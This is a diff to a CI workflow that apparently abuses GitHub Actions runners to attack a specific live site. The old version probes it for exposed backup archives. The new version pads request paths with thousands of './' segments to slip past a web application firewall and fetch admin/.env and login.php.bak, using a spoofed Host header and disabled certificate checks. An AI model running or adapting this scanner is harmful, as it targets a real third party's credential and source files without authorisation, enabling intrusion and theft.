@@ -5,19 +5,23 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     strategy:
-      max-parallel: 20
+      max-parallel: 16
       matrix:
-        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
+        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15]
     steps:
-      - name: arch
+      - name: longwaf
         env:
           IDX: ${{ matrix.idx }}
         run: |
           python3 - <<'PY'
-          import os,requests
-          B='https://mining.aipopo.click'; ps=['/backup.tar','/backup.tar.gz','/backup.tgz','/backup.rar','/backup.7z','/www.tar.gz','/admin.tar.gz','/site.tar.gz','/source.tar.gz','/mining.tar.gz','/api.tar.gz','/backend.tar.gz','/backend/admin.tar.gz','/admin/admin.tar.gz','/admin.tar','/www.rar','/www.7z','/dump.tar.gz','/db.tar.gz','/mining.tar']
-          p=ps[int(os.environ['IDX'])]
+          import os,http.client
+          IP='134.122.128.29'; H='mining.aipopo.click'; i=int(os.environ['IDX'])
+          ns=[100,300,500,800,1000,1500,2000,3000]
+          paths=[]
+          for n in ns: paths.append('/'+'./'*n+'admin/login.php.bak')
+          for n in ns: paths.append('/'+'./'*n+'admin/.env')
+          p=paths[i]
           try:
-            r=requests.get(B+p,timeout=15); print('ARC',os.environ['IDX'],p,r.status_code,len(r.content),r.headers.get('content-type'),'SPA' if 'CryptoMine' in r.text else repr(r.content[:40]),flush=True)
-          except Exception as e: print('ARC',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
+            c=http.client.HTTPSConnection(IP,443,timeout=15,context=__import__('ssl')._create_unverified_context()); c.request('GET',p,headers={'Host':H}); r=c.getresponse(); d=r.read(1500).decode(errors='replace'); print('LONG',i,len(p),r.status,r.getheader('server'),len(d),d[:160].replace('\n',' '),flush=True); c.close()
+          except Exception as e: print('LONG',i,len(p),'ERR',str(e)[:80],flush=True)
           PY
